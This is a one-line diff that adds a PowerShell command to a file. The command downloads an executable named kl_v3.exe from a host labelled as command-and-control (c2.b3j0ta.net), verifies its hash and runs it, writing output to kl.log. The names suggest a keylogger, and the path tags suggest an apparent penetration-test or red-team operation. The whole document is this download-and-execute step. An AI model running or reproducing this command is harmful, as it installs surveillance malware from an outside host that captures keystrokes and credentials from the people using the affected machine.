@@ -1,1 +1,1 @@
-
+$d=Join-Path $env:LOCALAPPDATA 'PT-2026-003\kl_v3.exe'; New-Item -ItemType Directory -Path (Split-Path $d) -Force | Out-Null; Invoke-WebRequest -UseBasicParsing -Uri 'https://c2.b3j0ta.net/pt-2026-003/t1053-005/kl_v3.exe' -OutFile $d; if ((Get-FileHash $d -Algorithm SHA256).Hash -ne '88D65890720BA26D130C09051972298F205E1BB3A9E9AB2EA81B947A8CF43D38') { Remove-Item $d -Force; throw 'Hash divergente' }; Start-Process -FilePath $d -ArgumentList ('-o "'+(Join-Path $env:LOCALAPPDATA 'PT-2026-003\kl.log')+'" -d 0')
